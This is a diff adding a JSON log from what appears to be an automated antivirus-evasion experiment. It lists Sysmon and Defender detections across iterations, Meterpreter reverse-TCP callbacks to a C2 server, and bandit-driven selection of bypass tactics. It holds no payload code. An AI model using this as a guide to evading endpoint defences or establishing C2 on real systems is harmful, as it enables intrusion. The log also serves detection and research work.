+      "event_type": "behavioral",
+      "rule_name": "Executable file dropped in folder commonly used by malware",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92213",
+        "rule_level": 15,
+        "process_name": "powershell.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1105"
+        ],
+        "mitre_tactics": [
+          "Command and Control"
+        ],
+        "count": 1
+      },
+      "iteration": 3
+    },
+    {
+      "event_id": "4104",
+      "timestamp": 1796395600.972,
+      "event_type": "behavioral",
+      "rule_name": "Powershell executing process discovery",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "91815",
+        "rule_level": 4,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": " $ErrorActionPreference = \\\"Continue\\\" Set-Location \\\"C:\\\\AgentWorkspace\\\\bin\\\" Get-Process -Name \\\"payload_iter_3\\\" -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue  # Background job: poll TCP connections $pollJob = ...[TRUNCATED]",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1057"
+        ],
+        "mitre_tactics": [
+          "Discovery"
+        ],
+        "count": 1
+      },
+      "iteration": 3
+    },
+    {
+      "event_id": "4672",
+      "timestamp": 1796395602.961,
+      "event_type": "behavioral",
+      "rule_name": "Special privileges assigned to new logon.",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "67028",
+        "rule_level": 3,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1484"
+        ],
+        "mitre_tactics": [
+          "Defense Evasion",
+          "Privilege Escalation"
+        ],
+        "count": 6
+      },
+      "iteration": 3
+    },
+    {
+      "event_id": "4624",
+      "timestamp": 1796395603.382,
+      "event_type": "behavioral",
+      "rule_name": "Windows Logon Success",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "60106",
+        "rule_level": 3,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1078"
+        ],
+        "mitre_tactics": [
+          "Defense Evasion",
+          "Persistence",
+          "Privilege Escalation",
+          "Initial Access"
+        ],
+        "count": 5
+      },
+      "iteration": 3
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796395638.631,
+      "event_type": "behavioral",
+      "rule_name": "Application Compatibility Database launched",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92058",
+        "rule_level": 12,
+        "process_name": "sdbinst.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\sdbinst.exe",
+        "target_image": "",
+        "command_line": "C:\\\\WINDOWS\\\\system32\\\\sdbinst.exe  -q C:\\\\WINDOWS\\\\appcompat\\\\cloudsdb\\\\apppatch.sdb",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1546.011"
+        ],
+        "mitre_tactics": [
+          "Privilege Escalation",
+          "Persistence"
+        ],
+        "count": 1
+      },
+      "iteration": 3
+    },
+    {
+      "timestamp": 1796395665.21987,
+      "source": "C2 Server",
+      "event_id": "C2-SESSION-ITER-3",
+      "event_type": "CallbackEstablished",
+      "rule_name": "\u0110\u00e3 t\u1ea1o th\u00e0nh c\u00f4ng k\u00eanh li\u00ean l\u1ea1c C2 (Reverse TCP Session Active, Latency: 1200ms)",
+      "details": {
+        "rule_level": 1,
+        "status": "CONNECTED",
+        "latency_ms": 1200,
+        "channel": "Meterpreter / Reverse TCP"
+      },
+      "iteration": 3
+    },
+    {
+      "event_id": "1116",
+      "timestamp": 1796396046.164,
+      "event_type": "defender_behavioral",
+      "rule_name": "Windows Defender: Antimalware platform detected  potentially unwanted software ()",
+      "source": "Wazuh",
+      "details": {
+        "rule_id": "62123",
+        "rule_level": 12,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [],
+        "mitre_tactics": [],
+        "count": 3,
+        "detection_scope": "behavioral",
+        "detection_type": "behavioral"
+      },
+      "iteration": 4
+    },
+    {
+      "event_id": "1117",
+      "timestamp": 1796396090.082,
+      "event_type": "defender_behavioral",
+      "rule_name": "Windows Defender: Antimalware platform performed an action to protect you from potentially unwanted software ()",
+      "source": "Wazuh",
+      "details": {
+        "rule_id": "62124",
+        "rule_level": 3,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [],
+        "mitre_tactics": [],
+        "count": 4,
+        "detection_scope": "behavioral",
+        "detection_type": "behavioral"
+      },
+      "iteration": 4
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396046.764,
+      "event_type": "behavioral",
+      "rule_name": "Windows command prompt started by an abnormal process",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92052",
+        "rule_level": 4,
+        "process_name": "cmd.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\cmd.exe",
+        "target_image": "",
+        "command_line": "\\\"c:\\\\windows\\\\system32\\\\cmd.exe\\\" /c \\\"powershell -Command \\\"Start-Sleep -Seconds 10\\\"\\\"",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1059.003"
+        ],
+        "mitre_tactics": [
+          "Execution"
+        ],
+        "count": 1
+      },
+      "iteration": 4
+    },
+    {
+      "event_id": "5007",
+      "timestamp": 1796396046.799,
+      "event_type": "behavioral",
+      "rule_name": "Windows Defender: Antimalware platform feature configuration changed",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "62154",
+        "rule_level": 5,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [],
+        "mitre_tactics": [],
+        "count": 8
+      },
+      "iteration": 4
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396047.352,
+      "event_type": "behavioral",
+      "rule_name": "Discovery activity executed",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92031",
+        "rule_level": 3,
+        "process_name": "net.exe",
+        "image": "C:\\\\Windows\\\\SysWOW64\\\\net.exe",
+        "target_image": "",
+        "command_line": "net.exe accounts",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1087"
+        ],
+        "mitre_tactics": [
+          "Discovery"
+        ],
+        "count": 4
+      },
+      "iteration": 4
+    },
+    {
+      "event_id": "4624",
+      "timestamp": 1796396048.317,
+      "event_type": "behavioral",
+      "rule_name": "Windows Logon Success",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "60106",
+        "rule_level": 3,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1078"
+        ],
+        "mitre_tactics": [
+          "Defense Evasion",
+          "Persistence",
+          "Privilege Escalation",
+          "Initial Access"
+        ],
+        "count": 2
+      },
+      "iteration": 4
+    },
+    {
+      "event_id": "4672",
+      "timestamp": 1796396048.615,
+      "event_type": "behavioral",
+      "rule_name": "Special privileges assigned to new logon.",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "67028",
+        "rule_level": 3,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1484"
+        ],
+        "mitre_tactics": [
+          "Defense Evasion",
+          "Privilege Escalation"
+        ],
+        "count": 5
+      },
+      "iteration": 4
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396048.652,
+      "event_type": "behavioral",
+      "rule_name": "Suspicious Windows cmd shell execution",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92032",
+        "rule_level": 3,
+        "process_name": "powershell.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+        "target_image": "",
+        "command_line": "powershell  -Command \\\"Start-Sleep -Seconds 10\\\"",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1087",
+          "T1059.003"
+        ],
+        "mitre_tactics": [
+          "Discovery",
+          "Execution"
+        ],
+        "count": 1
+      },
+      "iteration": 4
+    },
+    {
+      "event_id": "11",
+      "timestamp": 1796396048.861,
+      "event_type": "behavioral",
+      "rule_name": "Executable file dropped in folder commonly used by malware",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92213",
+        "rule_level": 15,
+        "process_name": "powershell.exe",
+        "image": "C:\\\\WINDOWS\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1105"
+        ],
+        "mitre_tactics": [
+          "Command and Control"
+        ],
+        "count": 2
+      },
+      "iteration": 4
+    },
+    {
+      "event_id": "4104",
+      "timestamp": 1796396049.666,
+      "event_type": "behavioral",
+      "rule_name": "Powershell executing process discovery",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "91815",
+        "rule_level": 4,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": " $ErrorActionPreference = \\\"Continue\\\" Set-Location \\\"C:\\\\AgentWorkspace\\\\bin\\\" Get-Process -Name \\\"payload_iter_4\\\" -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue  # Background job: poll TCP connections $pollJob = ...[TRUNCATED]",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1057"
+        ],
+        "mitre_tactics": [
+          "Discovery"
+        ],
+        "count": 1
+      },
+      "iteration": 4
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396063.027,
+      "event_type": "behavioral",
+      "rule_name": "Windows command prompt started by an abnormal process",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92052",
+        "rule_level": 4,
+        "process_name": "cmd.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\cmd.exe",
+        "target_image": "",
+        "command_line": "\\\"c:\\\\windows\\\\system32\\\\cmd.exe\\\" /c \\\"sftp-server.exe \\\"",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1059.003"
+        ],
+        "mitre_tactics": [
+          "Execution"
+        ],
+        "count": 1
+      },
+      "iteration": 4
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396063.027,
+      "event_type": "behavioral",
+      "rule_name": "Suspicious Windows cmd shell execution",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92032",
+        "rule_level": 3,
+        "process_name": "sftp-server.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\OpenSSH\\\\sftp-server.exe",
+        "target_image": "",
+        "command_line": "\\\"sftp-server.exe \\\"",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1087",
+          "T1059.003"
+        ],
+        "mitre_tactics": [
+          "Discovery",
+          "Execution"
+        ],
+        "count": 1
+      },
+      "iteration": 4
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396063.254,
+      "event_type": "behavioral",
+      "rule_name": "Windows command prompt started by an abnormal process",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92052",
+        "rule_level": 4,
+        "process_name": "cmd.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\cmd.exe",
+        "target_image": "",
+        "command_line": "\\\"c:\\\\windows\\\\system32\\\\cmd.exe\\\" /c \\\"powershell -ExecutionPolicy Bypass -File \\\"C:\\\\AgentWorkspace\\\\exec_probe.ps1\\\"\\\"",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1059.003"
+        ],
+        "mitre_tactics": [
+          "Execution"
+        ],
+        "count": 1
+      },
+      "iteration": 4
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396063.925,
+      "event_type": "behavioral",
+      "rule_name": "Powershell process spawned powershell instance",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92027",
+        "rule_level": 4,
+        "process_name": "powershell.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+        "target_image": "",
+        "command_line": "\\\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\\\" -Version 5.1 -s -NoLogo -NoProfile",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1059.001"
+        ],
+        "mitre_tactics": [
+          "Execution"
+        ],
+        "count": 1
+      },
+      "iteration": 4
+    },
+    {
+      "event_id": "11",
+      "timestamp": 1796396064.008,
+      "event_type": "behavioral",
+      "rule_name": "Executable file dropped in folder commonly used by malware",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92213",
+        "rule_level": 15,
+        "process_name": "powershell.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1105"
+        ],
+        "mitre_tactics": [
+          "Command and Control"
+        ],
+        "count": 1
+      },
+      "iteration": 4
+    },
+    {
+      "timestamp": 1796396122.513814,
+      "source": "C2 Server",
+      "event_id": "C2-SESSION-ITER-4",
+      "event_type": "CallbackEstablished",
+      "rule_name": "\u0110\u00e3 t\u1ea1o th\u00e0nh c\u00f4ng k\u00eanh li\u00ean l\u1ea1c C2 (Reverse TCP Session Active, Latency: 1200ms)",
+      "details": {
+        "rule_level": 1,
+        "status": "CONNECTED",
+        "latency_ms": 1200,
+        "channel": "Meterpreter / Reverse TCP"
+      },
+      "iteration": 4
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396392.832,
+      "event_type": "behavioral",
+      "rule_name": "Windows command prompt started by an abnormal process",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92052",
+        "rule_level": 4,
+        "process_name": "cmd.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\cmd.exe",
+        "target_image": "",
+        "command_line": "\\\"c:\\\\windows\\\\system32\\\\cmd.exe\\\" /c \\\"powershell -Command \\\"Start-Sleep -Seconds 10\\\"\\\"",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1059.003"
+        ],
+        "mitre_tactics": [
+          "Execution"
+        ],
+        "count": 1
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "5007",
+      "timestamp": 1796396392.863,
+      "event_type": "behavioral",
+      "rule_name": "Windows Defender: Antimalware platform feature configuration changed",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "62154",
+        "rule_level": 5,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [],
+        "mitre_tactics": [],
+        "count": 6
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396392.871,
+      "event_type": "behavioral",
+      "rule_name": "Discovery activity executed",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92031",
+        "rule_level": 3,
+        "process_name": "net.exe",
+        "image": "C:\\\\Windows\\\\SysWOW64\\\\net.exe",
+        "target_image": "",
+        "command_line": "net.exe accounts",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1087"
+        ],
+        "mitre_tactics": [
+          "Discovery"
+        ],
+        "count": 4
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396392.908,
+      "event_type": "behavioral",
+      "rule_name": "Suspicious Windows cmd shell execution",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92032",
+        "rule_level": 3,
+        "process_name": "powershell.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+        "target_image": "",
+        "command_line": "powershell  -Command \\\"Start-Sleep -Seconds 10\\\"",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1087",
+          "T1059.003"
+        ],
+        "mitre_tactics": [
+          "Discovery",
+          "Execution"
+        ],
+        "count": 1
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "11",
+      "timestamp": 1796396393.044,
+      "event_type": "behavioral",
+      "rule_name": "Executable file dropped in folder commonly used by malware",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92213",
+        "rule_level": 15,
+        "process_name": "powershell.exe",
+        "image": "C:\\\\WINDOWS\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1105"
+        ],
+        "mitre_tactics": [
+          "Command and Control"
+        ],
+        "count": 2
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "4104",
+      "timestamp": 1796396394.504,
+      "event_type": "behavioral",
+      "rule_name": "Powershell executing process discovery",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "91815",
+        "rule_level": 4,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": " $ErrorActionPreference = \\\"Continue\\\" Set-Location \\\"C:\\\\AgentWorkspace\\\\bin\\\" Get-Process -Name \\\"payload_iter_5\\\" -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue  # Background job: poll TCP connections $pollJob = ...[TRUNCATED]",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1057"
+        ],
+        "mitre_tactics": [
+          "Discovery"
+        ],
+        "count": 1
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "4624",
+      "timestamp": 1796396394.57,
+      "event_type": "behavioral",
+      "rule_name": "Windows Logon Success",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "60106",
+        "rule_level": 3,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1078"
+        ],
+        "mitre_tactics": [
+          "Defense Evasion",
+          "Persistence",
+          "Privilege Escalation",
+          "Initial Access"
+        ],
+        "count": 4
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396394.664,
+      "event_type": "behavioral",
+      "rule_name": "Application Compatibility Database launched",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92058",
+        "rule_level": 12,
+        "process_name": "sdbinst.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\sdbinst.exe",
+        "target_image": "",
+        "command_line": "C:\\\\WINDOWS\\\\system32\\\\sdbinst.exe  -q C:\\\\WINDOWS\\\\appcompat\\\\cloudsdb\\\\apppatch.sdb",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1546.011"
+        ],
+        "mitre_tactics": [
+          "Privilege Escalation",
+          "Persistence"
+        ],
+        "count": 1
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "10010",
+      "timestamp": 1796396395.503,
+      "event_type": "behavioral",
+      "rule_name": "Windows System error event",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "61102",
+        "rule_level": 5,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [],
+        "mitre_tactics": [],
+        "count": 1
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "4672",
+      "timestamp": 1796396395.573,
+      "event_type": "behavioral",
+      "rule_name": "Special privileges assigned to new logon.",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "67028",
+        "rule_level": 3,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1484"
+        ],
+        "mitre_tactics": [
+          "Defense Evasion",
+          "Privilege Escalation"
+        ],
+        "count": 3
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "7009",
+      "timestamp": 1796396395.707,
+      "event_type": "behavioral",
+      "rule_name": "Windows System error event",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "61102",
+        "rule_level": 5,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [],
+        "mitre_tactics": [],
+        "count": 1
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "7000",
+      "timestamp": 1796396395.78,
+      "event_type": "behavioral",
+      "rule_name": "Windows System error event",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "61102",
+        "rule_level": 5,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [],
+        "mitre_tactics": [],
+        "count": 1
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "10005",
+      "timestamp": 1796396395.812,
+      "event_type": "behavioral",
+      "rule_name": "Windows System error event",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "61102",
+        "rule_level": 5,
+        "process_name": "unknown",
+        "image": "",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [],
+        "mitre_tactics": [],
+        "count": 1
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396395.844,
+      "event_type": "behavioral",
+      "rule_name": "Windows command prompt started by an abnormal process",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92052",
+        "rule_level": 4,
+        "process_name": "cmd.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\cmd.exe",
+        "target_image": "",
+        "command_line": "\\\"c:\\\\windows\\\\system32\\\\cmd.exe\\\" /c \\\"sftp-server.exe \\\"",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1059.003"
+        ],
+        "mitre_tactics": [
+          "Execution"
+        ],
+        "count": 1
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396395.884,
+      "event_type": "behavioral",
+      "rule_name": "Suspicious Windows cmd shell execution",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92032",
+        "rule_level": 3,
+        "process_name": "sftp-server.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\OpenSSH\\\\sftp-server.exe",
+        "target_image": "",
+        "command_line": "\\\"sftp-server.exe \\\"",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1087",
+          "T1059.003"
+        ],
+        "mitre_tactics": [
+          "Discovery",
+          "Execution"
+        ],
+        "count": 1
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396395.959,
+      "event_type": "behavioral",
+      "rule_name": "Windows command prompt started by an abnormal process",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92052",
+        "rule_level": 4,
+        "process_name": "cmd.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\cmd.exe",
+        "target_image": "",
+        "command_line": "\\\"c:\\\\windows\\\\system32\\\\cmd.exe\\\" /c \\\"powershell -ExecutionPolicy Bypass -File \\\"C:\\\\AgentWorkspace\\\\exec_probe.ps1\\\"\\\"",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1059.003"
+        ],
+        "mitre_tactics": [
+          "Execution"
+        ],
+        "count": 1
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396396.119,
+      "event_type": "behavioral",
+      "rule_name": "Powershell process spawned powershell instance",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92027",
+        "rule_level": 4,
+        "process_name": "powershell.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+        "target_image": "",
+        "command_line": "\\\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\\\" -Version 5.1 -s -NoLogo -NoProfile",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1059.001"
+        ],
+        "mitre_tactics": [
+          "Execution"
+        ],
+        "count": 1
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "11",
+      "timestamp": 1796396396.151,
+      "event_type": "behavioral",
+      "rule_name": "Executable file dropped in folder commonly used by malware",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92213",
+        "rule_level": 15,
+        "process_name": "powershell.exe",
+        "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+        "target_image": "",
+        "command_line": "",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1105"
+        ],
+        "mitre_tactics": [
+          "Command and Control"
+        ],
+        "count": 2
+      },
+      "iteration": 5
+    },
+    {
+      "event_id": "1",
+      "timestamp": 1796396396.296,
+      "event_type": "behavioral",
+      "rule_name": "Discovery activity executed",
+      "source": "Sysmon",
+      "details": {
+        "rule_id": "92031",
+        "rule_level": 3,
+        "process_name": "net1.exe",
+        "image": "C:\\\\Windows\\\\SysWOW64\\\\net1.exe",
+        "target_image": "",
+        "command_line": "C:\\\\WINDOWS\\\\system32\\\\net1 accounts",
+        "granted_access": "",
+        "mitre_ids": [
+          "T1087"
+        ],
+        "mitre_tactics": [
+          "Discovery"
+        ],
+        "count": 1
+      },
+      "iteration": 5
+    },
+    {
+      "timestamp": 1796396453.2177186,
+      "source": "C2 Server",
+      "event_id": "C2-SESSION-ITER-5",
+      "event_type": "CallbackEstablished",
+      "rule_name": "\u0110\u00e3 t\u1ea1o th\u00e0nh c\u00f4ng k\u00eanh li\u00ean l\u1ea1c C2 (Reverse TCP Session Active, Latency: 1200ms)",
+      "details": {
+        "rule_level": 1,
+        "status": "CONNECTED",
+        "latency_ms": 1200,
+        "channel": "Meterpreter / Reverse TCP"
+      },
+      "iteration": 5
+    }
+  ],
+  "reasoning_entries": [
+    {
+      "id": "reasoning_1796394502927",
+      "iteration": 1,
+      "timestamp": 1796394502.9270787,
+      "phase": "tactic_selection",
+      "thought_process": "[UCB1 Only] Naive baseline probe (SLOT_1_00_raw / no-bypass). DeepSeek-R1 inference disabled. Exploration via UCB1 bandit.",
+      "reasoning_trace": "Ablation Study Active: DeepSeek-R1 inference disabled. Selection determined purely by UCB1 bandit.",
+      "tactic_scores": [
+        {
+          "tactic_id": "SLOT_1_01",
+          "score": 1.0
+        }
+      ],
+      "ucb_result": {
+        "selected_tactic": "SLOT_1_01",
+        "ucb_score": 1.0,
+        "force_param_mutation": false
+      },
+      "root_cause_analysis": ""
+    },
+    {
+      "id": "reasoning_1796394502927",
+      "iteration": 1,
+      "timestamp": 1796394502.9272048,
+      "phase": "planning",
+      "thought_process": "[UCB1 Only] Naive baseline probe (SLOT_1_00_raw / no-bypass). DeepSeek-R1 inference disabled. Exploration via UCB1 bandit.",
+      "reasoning_trace": "[UCB1 Only] Naive baseline probe (SLOT_1_00_raw / no-bypass). DeepSeek-R1 inference disabled. Exploration via UCB1 bandit.",
+      "tactic_scores": [],
+      "ucb_result": null,
+      "root_cause_analysis": ""
+    },
+    {
+      "id": "reasoning_1796394776497",
+      "iteration": 1,
+      "timestamp": 1796394776.4978642,
+      "phase": "evaluation",
+      "thought_process": "Windows Defender statically detected and blocked payload (2 static events), no callback.",
+      "reasoning_trace": "",
+      "tactic_scores": [],
+      "ucb_result": null,
+      "root_cause_analysis": "Windows Defender statically detected and blocked payload (2 static events), no callback."
+    },
+    {
+      "id": "reasoning_1796394776524",
+      "iteration": 1,
+      "timestamp": 1796394776.5243182,
+      "phase": "state_update",
+      "thought_process": "State update: PROMOTED_NEW_BEST, delta: 0.00",
+      "reasoning_trace": "",
+      "tactic_scores": [],
+      "ucb_result": null,
+      "root_cause_analysis": ""
+    },
+    {
+      "id": "reasoning_1796394977704",
+      "iteration": 2,
+      "timestamp": 1796394977.7047338,
+      "phase": "tactic_selection",
+      "thought_process": "[UCB1 Only] Selected SLOT_1_01 (score: 1.98, w_hist=1.0, LLM skipped)",
+      "reasoning_trace": "Ablation Study Active: DeepSeek-R1 inference disabled. Selection determined purely by UCB1 bandit equation over historical win rate and exploration bonus.",
+      "tactic_scores": [
+        {
+          "tactic_id": "SLOT_1_01",
+          "score": 1.0
+        },
+        {
+          "tactic_id": "SLOT_1_02",
+          "score": 1.0
+        },
+        {
+          "tactic_id": "SLOT_1_03",
+          "score": 1.0
+        },
+        {
+          "tactic_id": "SLOT_1_04",
+          "score": 1.0
+        },
+        {
+          "tactic_id": "SLOT_1_00_raw",
+          "score": 0.8650925785782755
+        }
+      ],
+      "ucb_result": {
+        "selected_tactic": "SLOT_1_01",
+        "ucb_score": 1.9821,
+        "force_param_mutation": false
+      },
+      "root_cause_analysis": ""
+    },
+    {
+      "id": "reasoning_1796394977706",
+      "iteration": 2,
+      "timestamp": 1796394977.7064464,
+      "phase": "planning",
+      "thought_process": "[UCB1 Only] Selected SLOT_1_01 for slot_1 based on UCB1 Only optimization",
+      "reasoning_trace": "[UCB1 Only] Selected SLOT_1_01 for slot_1 based on UCB1 Only optimization",
+      "tactic_scores": [],
+      "ucb_result": null,
+      "root_cause_analysis": ""
+    },
+    {
+      "id": "reasoning_1796395253130",
+      "iteration": 2,
+      "timestamp": 1796395253.130706,
+      "phase": "evaluation",
+      "thought_process": "No callback, no Defender alerts - payload crashed or failed to execute.",
+      "reasoning_trace": "",
+      "tactic_scores": [],
+      "ucb_result": null,
+      "root_cause_analysis": "No callback, no Defender alerts - payload crashed or failed to execute."
+    },
+    {
+      "id": "reasoning_1796395253162",
+      "iteration": 2,
+      "timestamp": 1796395253.1625793,
+      "phase": "state_update",
+      "thought_process": "State update: PROMOTED_NEW_BEST, delta: 25.00",
+      "reasoning_trace": "",
+      "tactic_scores": [],
+      "ucb_result": null,
+      "root_cause_analysis": ""
+    },
+    {
+      "id": "reasoning_1796395474330",
+      "iteration": 3,
+      "timestamp": 1796395474.3305306,
+      "phase": "tactic_selection",
+      "thought_process": "[UCB1 Only] Selected SLOT_1_02 (score: 2.16, w_hist=1.0, LLM skipped)",
+      "reasoning_trace": "Ablation Study Active: DeepSeek-R1 inference disabled. Selection determined purely by UCB1 bandit equation over historical win rate and exploration bonus.",
+      "tactic_scores": [
+        {
+          "tactic_id": "SLOT_1_01",
+          "score": 0.8517252528985174
+        },
+        {
+          "tactic_id": "SLOT_1_02",
+          "score": 1.0
+        },
+        {
+          "tactic_id": "SLOT_1_03",
+          "score": 1.0
+        },
+        {
+          "tactic_id": "SLOT_1_04",
+          "score": 1.0
+        },
+        {
